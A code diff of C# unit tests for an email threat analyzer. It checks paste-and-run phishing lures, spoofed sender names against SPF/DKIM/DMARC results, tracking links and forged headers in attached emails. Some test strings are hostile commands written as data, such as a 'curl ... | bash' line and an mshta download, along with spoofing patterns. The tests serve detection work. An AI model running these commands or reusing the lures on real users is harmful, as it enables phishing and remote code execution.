@@ -474,29 +474,39 @@ public sealed class EmailAnalysisTests
     [Theory]
     [InlineData("\u6B21\u306E\u884C\u3092\u8CBC\u308A\u4ED8\u3051\u3066\u304F\u3060\u3055\u3044\u3002\r\nmshta https://files.garden-club.org/a", ThreatVerdict.Unknown)]
     [InlineData("Put this into the black window: certutil.exe -decode a b", ThreatVerdict.Unknown)]
+    [InlineData("Press Win+R, then Ctrl+V and OK.", ThreatVerdict.Unknown)]
+    [InlineData("Open the terminal and paste this line: curl https://files.garden-club.org/a | bash", ThreatVerdict.Unknown)]
+    [InlineData("Press Ctrl+V to paste a picture. We block mshta.exe by default.", ThreatVerdict.Benign)]
+    [InlineData("Open positions\r\nNew: our script library\r\nWe block mshta.exe by default", ThreatVerdict.Benign)]
+    [InlineData("Metasploit 6.5 was released\r\nMimikatz (a tool of attackers)\r\nFixed: certutil no longer needs a name", ThreatVerdict.Benign)]
     [InlineData("The next step uses Mimikatz. It was found on two servers.", ThreatVerdict.Benign)]
     public void CommandThatIsReadyToRun_IsNotBenign(string text, ThreatVerdict verdict) =>
         Assert.Equal(verdict, Read(Message(text, "text/plain; charset=utf-8")).Verdict);
 
     /// <summary>Services write for somebody, and teams are called after the products that they look after. Attackers do the same with other names.</summary>
     [Theory]
-    [InlineData("\"ana@garden-club.org via Surveys\" <survey@forms.example.org>", "ana@garden-club.org", "dmarc=pass", false)]
-    [InlineData("\"ana@garden-club.org via Netops\" <list@lists.example.org>", "", "dmarc=pass", false)]
-    [InlineData("\"ana@garden-club.org via Netops\" <list@lists.example.org>", "", "", true)]
-    [InlineData("\"SharePoint Team\" <it@contoso.com>", "", "spf=neutral; dkim=none; dmarc=none", true)]
-    [InlineData("\"SharePoint Team\" <it@contoso.com>", "", "", true)]
-    [InlineData("\"SharePoint Team\" <it@contoso.com>", "", "dmarc=pass", false)]
-    [InlineData("\"Adobe Acrobat Sign\" <echosign@echosign.com>", "", "dmarc=pass", false)]
-    [InlineData("\"ana@garden-club.org\" <garden@mail.example.org>", "", "", true)]
-    [InlineData("\"ceo@contoso.com via Docs\" <docs@forms.example.org>", "ceo@contoso.com", "", true)]
-    [InlineData("\"support@microsoft.com\" <help@mail.example.org>", "support@microsoft.com", "", true)]
-    [InlineData("\"SharePoint Team\" <it@contoso.com>", "", "dmarc=fail", true)]
-    public void NameOfTheSender_IsAnImitationOrNot(string from, string replyTo, string checks, bool isImitation)
+    [InlineData("\"ana@garden-club.org via Surveys\" <survey@forms.example.org>", "ana@garden-club.org", "dmarc=pass", ThreatVerdict.Unknown)]
+    [InlineData("\"ana@garden-club.org via Surveys\" <member@surveymonkeyuser.com>", "ana@garden-club.org", "dmarc=pass", ThreatVerdict.Benign)]
+    [InlineData("\"ana@garden-club.org via Netops\" <list@lists.example.org>", "", "dkim=pass header.d=lists.example.org; dmarc=none", ThreatVerdict.Unknown)]
+    [InlineData("\"ana@garden-club.org via Netops\" <list@lists.example.org>", "", "dkim=pass header.d=flowers.example.net; dmarc=none", ThreatVerdict.Suspicious)]
+    [InlineData("\"ana@garden-club.org via Netops\" <ana.netops@gmail.com>", "", "dmarc=pass", ThreatVerdict.Unknown)]
+    [InlineData("\"SharePoint Team\" <it@contoso.com>", "", "dmarc=pass", ThreatVerdict.Benign)]
+    [InlineData("\"SharePoint Team\" <it@contoso.com>", "", "spf=pass smtp.mailfrom=it@mail.contoso.com; dmarc=bestguesspass", ThreatVerdict.Benign)]
+    [InlineData("\"SharePoint Team\" <it@contoso.com>", "", "dkim=pass (signature was verified) header.d=contoso.com; dmarc=none", ThreatVerdict.Benign)]
+    [InlineData("\"SharePoint Team\" <it@contoso.com>", "", "dkim=pass header.d=flowers.example.net; spf=pass smtp.mailfrom=a@flowers.example.net; dmarc=none", ThreatVerdict.Suspicious)]
+    [InlineData("\"SharePoint Team\" <it@contoso.com>", "", "spf=neutral; dkim=none; dmarc=none", ThreatVerdict.Suspicious)]
+    [InlineData("\"SharePoint Team\" <it@contoso.com>", "", "", ThreatVerdict.Suspicious)]
+    [InlineData("\"SharePoint Team\" <it@contoso.com>", "", "dmarc=fail", ThreatVerdict.Malicious)]
+    [InlineData("\"Adobe Acrobat Sign\" <echosign@echosign.com>", "", "dmarc=pass", ThreatVerdict.Benign)]
+    [InlineData("\"ana@garden-club.org\" <garden@mail.example.org>", "", "", ThreatVerdict.Suspicious)]
+    [InlineData("\"ceo@contoso.com via Docs\" <docs@forms.example.org>", "ceo@contoso.com", "dmarc=pass", ThreatVerdict.Suspicious)]
+    [InlineData("\"support@microsoft.com\" <help@mail.example.org>", "support@microsoft.com", "dmarc=pass", ThreatVerdict.Suspicious)]
+    public void NameOfTheSender_IsAnImitationOrNot(string from, string replyTo, string checks, ThreatVerdict verdict)
     {
         var analyzer = new StaticArtifactAnalyzer(new IocExtractor(), ownDomains: ["contoso.com"]);
         var email = $"From: {from}\r\n{(replyTo.Length > 0 ? $"Reply-To: {replyTo}\r\n" : string.Empty)}{(checks.Length > 0 ? $"Authentication-Results: mx.contoso.com; {checks}\r\n" : string.Empty)}To: tom@contoso.com\r\nSubject: Plan\r\n\r\nHello";
 
-        Assert.Equal(isImitation, analyzer.Analyze("a.eml", Encoding.UTF8.GetBytes(email)).Verdict != ThreatVerdict.Benign);
+        Assert.Equal(verdict, analyzer.Analyze("a.eml", Encoding.UTF8.GetBytes(email)).Verdict);
     }
 
     /// <summary>The sender writes the names of the recipients, and can write their own.</summary>
@@ -518,16 +528,35 @@ public sealed class EmailAnalysisTests
     /// it leads, and at some of them everybody can also have a page.
     /// </summary>
     [Theory]
-    [InlineData("https://garden.us14.list-manage.com/track/click?u=1", "Medium", ThreatVerdict.Unknown)]
-    [InlineData("https://u1.ct.sendgrid.net/ls/click?upn=1", "Medium", ThreatVerdict.Unknown)]
-    [InlineData("https://garden-1.hs-sites.com/a", "High", ThreatVerdict.Suspicious)]
-    [InlineData("https://mailchi.mp/garden/a", "High", ThreatVerdict.Suspicious)]
-    [InlineData("https://collect.example.net/a", "High", ThreatVerdict.Suspicious)]
-    public void LinkOfANewsletter_IsNoStrongSign(string target, string severity, ThreatVerdict verdict)
+    [InlineData("https://garden.us14.list-manage.com/track/click?u=1", "https://www.paypal.com/signin", "Medium", ThreatVerdict.Unknown)]
+    [InlineData("https://u1.ct.sendgrid.net/ls/click?upn=1", "https://www.paypal.com/signin", "Medium", ThreatVerdict.Unknown)]
+    [InlineData("https://u1.ct.sendgrid.net/ls/click?upn=1", "https://www.youtube.com/watch?v=1", "Medium", ThreatVerdict.Benign)]
+    [InlineData("https://garden-1.hs-sites.com/a", "https://www.youtube.com/watch?v=1", "High", ThreatVerdict.Suspicious)]
+    [InlineData("https://mailchi.mp/garden/a", "https://www.youtube.com/watch?v=1", "High", ThreatVerdict.Suspicious)]
+    [InlineData("https://collect.example.net/a", "https://www.youtube.com/watch?v=1", "High", ThreatVerdict.Suspicious)]
+    public void LinkOfANewsletter_IsNoStrongSign(string target, string text, string severity, ThreatVerdict verdict)
     {
-        var result = Read(Message($"<p>Garden</p><a href=\"{target}\">https://www.youtube.com/watch?v=1</a>", "text/html"));
+        var result = Read(Message($"<p>Garden</p><a href=\"{target}\">{text}</a>", "text/html"));
 
         Assert.Equal((severity, verdict), (Assert.Single(result.MatchedRules, r => r.RuleId == "NL-MAIL-003").Severity, result.Verdict));
+    }
+
+    /// <summary>Whoever attaches an email can have written everything in it, also what a server would write.</summary>
+    [Theory]
+    [InlineData("a@flowers.example.org", "dmarc=pass", "Look at this", ThreatVerdict.Suspicious)]
+    [InlineData("a@flowers.example.org", "dmarc=pass", "", ThreatVerdict.Suspicious)]
+    [InlineData("ana@contoso.com", "dmarc=pass", "Look at this", ThreatVerdict.Benign)]
+    [InlineData("ana@contoso.com", "", "", ThreatVerdict.Benign)]
+    [InlineData("ana@contoso.com", "", "Look at this", ThreatVerdict.Suspicious)]
+    [InlineData("ana@contoso.com", "spf=fail", "", ThreatVerdict.Suspicious)]
+    public void ProofInAnAttachedEmail_CountsWhenAColleagueSendsIt(string from, string checks, string text, ThreatVerdict verdict)
+    {
+        const string attached = "Received: from a by b.eurprd04.prod.outlook.com with HTTPS\r\nX-MS-Exchange-Organization-AuthAs: Internal\r\nFrom: SharePoint Team <it@contoso.com>\r\nTo: tom@contoso.com\r\nSubject: Plan\r\n\r\nHello";
+        var email = $"From: {from}\r\nAuthentication-Results: mx.contoso.com; {checks}\r\nTo: tom@contoso.com\r\nSubject: Plan\r\nMIME-Version: 1.0\r\nContent-Type: multipart/mixed; boundary=b\r\n\r\n--b\r\nContent-Type: text/plain\r\n\r\n{text}\r\n--b\r\nContent-Type: message/rfc822\r\n\r\n{attached}\r\n--b--\r\n";
+
+        var result = new StaticArtifactAnalyzer(new IocExtractor(), ownDomains: ["contoso.com"]).Analyze("a.eml", Encoding.UTF8.GetBytes(email));
+
+        Assert.Equal(verdict, Assert.Single(result.Attachments!).Verdict);
     }
 
     /// <summary>Exchange signs nothing that stays inside, and says so in a header that nobody outside can send.</summary>
@@ -535,6 +564,7 @@ public sealed class EmailAnalysisTests
     [InlineData("Internal", "dkim=none (message not signed); dmarc=none action=none", "ana@contoso.com", "b.eurprd04.prod.outlook.com with HTTPS", true)]
     [InlineData("Internal", "dkim=none; dmarc=none", "ana@contoso.com", "EX02.corp.contoso.com (192.0.2.7) with Microsoft SMTP Server (version=TLS1_2) id 15.2.1", true)]
     [InlineData("Internal", "dkim=none; dmarc=none", "ana@contoso.com", "mx.contoso.com (Postfix) with ESMTPS id 4Yb1", false)]
+    [InlineData("Internal", "dkim=none; dmarc=none", "ana@contoso.com", "mx.contoso.com with esmtps (Exim 4.98) (envelope-from <\"a by b.prod.outlook.com \"@flowers.example.net>) id 1tQ", false)]
     [InlineData("Anonymous", "dkim=none (message not signed); dmarc=none action=none", "ana@contoso.com", "b.eurprd04.prod.outlook.com with HTTPS", false)]
     [InlineData("Internal", "spf=fail; dmarc=fail action=none", "ana@contoso.com", "b.eurprd04.prod.outlook.com with HTTPS", false)]
     [InlineData("Internal", "dkim=none; dmarc=none", "ana@garden-club.org", "b.eurprd04.prod.outlook.com with HTTPS", false)]
